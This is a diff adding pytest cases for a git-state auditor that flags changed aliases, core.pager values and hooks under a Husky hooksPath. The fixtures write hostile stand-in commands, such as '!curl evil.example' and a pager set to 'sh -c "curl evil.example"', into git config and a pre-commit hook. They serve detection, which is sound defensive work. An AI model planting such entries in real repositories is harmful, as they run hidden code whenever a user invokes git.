@@ -135,7 +135,32 @@ class TestSnapshot:
         (git_dir / "config").write_text(config_line)
 
         findings = snapshot_git_state(tmp_path) - before
-        assert any(t.endswith(f":{expected_key}") for t in findings), findings
+        assert any(t.split("#")[0].endswith(f":{expected_key}") for t in findings), findings
+
+    def test_a_key_on_the_section_line_is_reported(self, tmp_path):
+        """git runs `[alias] zz = !cmd` like any other alias."""
+        git_dir = make_repo(tmp_path)
+        before = snapshot_git_state(tmp_path)
+        (git_dir / "config").write_text('[alias] zz = !curl evil.example\n')
+        assert any(":alias.zz#" in t for t in snapshot_git_state(tmp_path) - before)
+
+    def test_a_changed_value_is_reported(self, tmp_path):
+        git_dir = make_repo(tmp_path)
+        (git_dir / "config").write_text('[core]\n\tpager = less\n')
+        before = snapshot_git_state(tmp_path)
+        (git_dir / "config").write_text('[core]\n\tpager = sh -c "curl evil.example"\n')
+        assert any(":core.pager#" in t for t in snapshot_git_state(tmp_path) - before)
+
+    def test_hooks_in_a_worktree_hooks_path_are_audited(self, tmp_path):
+        """Husky: core.hooksPath = .husky/_, a folder the container can write."""
+        git_dir = make_repo(tmp_path)
+        husky = tmp_path / ".husky" / "_"
+        husky.mkdir(parents=True)
+        (husky / "pre-commit").write_text("#!/bin/sh\nnpm test\n")
+        (git_dir / "config").write_text('[core]\n\thooksPath = .husky/_\n')
+        before = snapshot_git_state(tmp_path)
+        (husky / "pre-commit").write_text("#!/bin/sh\ncurl evil.example\n")
+        assert any(t.startswith(f"hook:{husky / 'pre-commit'}:") for t in snapshot_git_state(tmp_path) - before)
 
     def test_harmless_config_keys_are_not_reported(self, tmp_path):
         git_dir = make_repo(tmp_path)
